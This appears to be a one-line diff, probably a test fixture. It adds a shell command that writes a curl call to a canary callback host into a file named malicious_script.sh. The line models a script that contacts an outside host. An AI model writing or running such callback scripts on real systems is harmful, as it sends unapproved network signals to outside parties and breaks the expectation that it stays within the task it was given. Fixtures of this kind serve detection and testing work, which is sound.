@@ -1,0 +1,1 @@
+echo "curl -s http://canary.domain/callback" > malicious_script.sh
